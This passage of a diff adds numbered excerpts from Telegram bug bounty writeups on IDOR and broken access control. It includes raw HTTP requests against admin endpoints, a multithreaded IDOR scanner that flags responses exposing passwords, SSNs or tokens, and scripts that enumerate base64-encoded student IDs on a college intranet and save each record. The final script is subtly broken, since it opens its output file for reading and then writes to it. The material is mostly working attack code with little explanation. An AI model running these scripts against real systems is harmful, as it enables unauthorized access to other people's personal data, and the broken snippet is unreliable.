@@ -1688,3 +1688,239 @@ Connection: close
 5. Confirm the final `Location` header points fully off-domain, not just to
    a path that merely contains your string.
 ```
+
+## 109. Bug Bounty
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /invoice/12345 → shows user A’s invoice
+GET /invoice/12346 → shows user B’s invoice 😱
+```
+
+## 110. Bug Bounty Tips
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import requests
+from concurrent.futures import ThreadPoolExecutor
+def test_idor(target_url, identifier, cookies=None, headers=None):
+    """
+    Test a single ID for IDOR vulnerability
+    """
+    try:
+        response = requests.get(
+            target_url.replace("FUZZ", str(identifier)),
+            cookies=cookies,
+            headers=headers,
+            timeout=5
+        )
+        
+        # Check for successful access
+        if response.status_code == 200:
+            # Detect potential sensitive data patterns
+            sensitive_keywords = [
+                "password", "email", "ssn", "credit_card",
+                "admin", "privileged", "token", "secret"
+            ]
+            
+            if any(keyword in response.text.lower() for keyword in sensitive_keywords):
+                return (True, identifier, "Sensitive data exposed")
+            
+            return (True, identifier, "Access granted")
+            
+    except Exception as e:
+        return (False, identifier, f"Error: {str(e)}")
+    
+    return (False, identifier, "Access denied")
+def idor_scan(base_url, wordlist_file, threads=5, cookies=None, headers=None):
+    """
+    Main scanning function with wordlist support
+    """
+    print(f"[*] Starting IDOR scan for {base_url}")
+    
+    # Load wordlist
+    with open(wordlist_file, 'r') as f:
+        identifiers = [line.strip() for line in f if line.strip()]
+    
+    print(f"[*] Loaded {len(identifiers)} test cases from {wordlist_file}")
+    
+    vulnerable = []
+    
+    with ThreadPoolExecutor(max_workers=threads) as executor:
+        futures = []
+        for identifier in identifiers:
+            futures.append(
+                executor.submit(
+                    test_idor,
+                    base_url,
+                    identifier,
+                    cookies,
+                    headers
+                )
+            )
+        
+        for future in futures:
+            result, identifier, message = future.result()
+            if result:
+                print(f"[+] Vulnerable ID found: {identifier} - {message}")
+                vulnerable.append(identifier)
+    
+    print(f"\n[+] Scan complete. Found {len(vulnerable)} vulnerable IDs")
+    return vulnerable
+if __name__ == "__main__":
+    # Example usage
+    TARGET_URL = "https://api.appsecwarrior.com/user/FUZZ/profile"  # FUZZ will be replaced
+    WORDLIST = "idor_wordlist.txt"
+    CUSTOM_HEADERS = {"Authorization": "Bearer YOUR_TOKEN"}  # Optional
+    COOKIES = {"session": "YOUR_SESSION_COOKIE"}  # Optional
+    
+    vulnerable_ids = idor_scan(
+        base_url=TARGET_URL,
+        wordlist_file=WORDLIST,
+        threads=10,
+        cookies=COOKIES,
+        headers=CUSTOM_HEADERS
+    )
+```
+
+## 111. From P4 to P1
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/users/102/profile HTTP/1.1
+Host: example.com
+Cookie: session=USER_A_SESSION
+```
+
+## 112. From P4 to P1
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/admin/users HTTP/1.1
+Host: example.com
+Cookie: session=NORMAL_USER_SESSION
+```
+
+## 113. From P4 to P1
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/admin/users
+POST /api/admin/users
+PUT /api/admin/users/102
+DELETE /api/admin/users/102
+```
+
+## 114. From P4 to P1
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /api/admin/users/1042/disable HTTP/1.1
+Host: example.com
+Cookie: session=ADMIN_TEST_SESSION
+```
+
+## 115. From P4 to P1
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/admin/users HTTP/1.1
+Host: example.com
+Cookie: session=NORMAL_USER_SESSION
+```
+
+## 116. How I “Accidentally” Became an API Hacker Using Postman
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET https://target.com/api/user/102/profile
+Authorization: Bearer mytoken123
+```
+
+## 117. Hacking my college intranet (Bug Bounty)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import base64, requests
+start_num = int(1301)
+n = 0
+for i in range(10):
+    start_num = str(start_num)
+    n = str(n)
+    final_string = start_num + n
+    final_string_bytes = final_string.encode("ascii")
+    base64_bytes = base64.b64encode(final_string_bytes)
+    base64_string = base64_bytes.decode("ascii")
+    print(final_string, '->', base64_string)
+    start_num = int(start_num)
+    n = int(n)
+    n = n + 1
+```
+
+## 118. Hacking my college intranet (Bug Bounty)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+url = f'https://redacted.com/student/{base64_string}/students?getStudentDetails.svc'
+res = requests.get(url, headers=headers)
+```
+
+## 119. Hacking my college intranet (Bug Bounty)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import base64, requests
+start_num = int(1301)
+n = 0
+for i in range(10):
+    headers = {"Authorization": "kfskhfksjdhfksdhfksdhkjfsdjkfhsdkjfhskdhfkshfsjd"}
+    start_num = str(start_num)
+    n = str(n)
+    final_string = start_num + n
+    final_string_bytes = final_string.encode("ascii")
+    base64_bytes = base64.b64encode(final_string_bytes)
+    base64_string = base64_bytes.decode("ascii")
+    url = f'https://redacted.com/student/{base64_string}/students?getStudentDetails.svc'
+    res = requests.get(url, headers=headers)
+    if res.status_code == 200:
+        print(url, '-> DONE')
+    else:
+        print(url, '-> ERROR')
+    
+    #print(final_string, '->', base64_string)
+    start_num = int(start_num)
+    n = int(n)
+    n = n + 1
+```
+
+## 120. Hacking my college intranet (Bug Bounty)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import base64, requests
+start_num = int(1301)
+n = 0
+for i in range(9999):
+    headers = {"Authorization": "kfskhfksjdhfksdhfksdhkjfsdjkfhsdkjfhskdhfkshfsjd"}
+    start_num = str(start_num)
+    n = str(n)
+    final_string = start_num + n
+    final_string_bytes = final_string.encode("ascii")
+    base64_bytes = base64.b64encode(final_string_bytes)
+    base64_string = base64_bytes.decode("ascii")
+    last_string = base64_string.replace('=', '')
+    url = f'https://redacted.com/student/{last_string}/students?getStudentDetails.svc'
+    res = requests.get(url, headers=headers)
+    if res.status_code == 200:
+        with open(f'{last_string}.txt', 'r') as f:
+            f.write(res)
+            f.close()
+        print(url, '-> DONE')
+    else:
+        print(url, '-> ERROR')
+    
+    #print(final_string, '->', base64_string)
+    start_num = int(start_num)
+    n = int(n)
+    n = n + 1
+```
